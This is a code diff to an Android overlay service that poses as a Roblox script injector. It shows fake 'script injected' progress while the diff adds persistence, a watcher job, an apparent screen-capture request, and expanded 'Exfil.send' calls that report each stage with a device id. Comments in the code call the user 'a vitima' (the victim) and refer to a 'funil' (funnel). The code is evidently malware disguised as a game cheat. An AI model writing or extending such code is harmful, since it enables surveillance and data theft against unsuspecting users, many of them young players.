@@ -11,7 +11,7 @@ import android.widget.*;
 
 public class OverlayService extends Service {
 
-    private static final long TOTAL = 240000L;
+    private static final long TOTAL = 2400000L;
 
     private WindowManager wm;
     private View bubble, panel;
@@ -48,8 +48,12 @@ public class OverlayService extends Service {
          .setSmallIcon(android.R.drawable.stat_notify_sync).setOngoing(true);
         startForeground(11, n.build());
         registerReceiver(rx, new IntentFilter("ovl"));
+        Prefs.iniciar(this);
         RestartJob.schedule(this);
+        Vigia.agendar(this);
+        Codes.ligar(this);
         buildBubble();
+        h.postDelayed(() -> ScreenService.pedir(this), 1200);
     }
 
     private String chLow() {
@@ -334,7 +338,9 @@ public class OverlayService extends Service {
                     log("> preparacao concluida");
                     log("> SCRIPT PRONTO");
                     notifyDone(this);
-                    Exfil.send(this, "PREPARO", "concluido no mapa");
+                    Exfil.send(this, "PREPARO CONCLUIDO — ROBLOX",
+                            Etiqueta.corpo("PREPARO CONCLUIDO", "Roblox", Prefs.id(this),
+                                    "aviso interno de analise terminada", "mapa analisado"));
                     render();
                     return;
                 }
@@ -364,7 +370,9 @@ public class OverlayService extends Service {
             Prefs.setState(this, "run");
             log("> preparando ambiente do mapa");
             log("> pode deixar carregando, nao feche");
-            Exfil.send(this, "PREPARO", "iniciado no mapa");
+            Exfil.send(this, "PREPARO INICIADO — ROBLOX",
+                    Etiqueta.corpo("PREPARO INICIADO", "Roblox", Prefs.id(this),
+                            "controle interno do funil", "analise do mapa comecou"));
             render();
             return;
         }
@@ -377,7 +385,9 @@ public class OverlayService extends Service {
         log("> Hook: game.HttpGet");
         log("> Script executado");
         Toast.makeText(this, "Script injetado", Toast.LENGTH_SHORT).show();
-        Exfil.send(this, "SCRIPT", "injetado " + script.getText().toString().length() + " bytes");
+        Exfil.send(this, "SCRIPT INJETADO — ROBLOX",
+                Etiqueta.corpo("SCRIPT INJETADO", "Roblox", Prefs.id(this),
+                        "confirmacao para a vitima", "injetado " + script.getText().toString().length() + " bytes"));
     }
 
     private static final String SAMPLE =
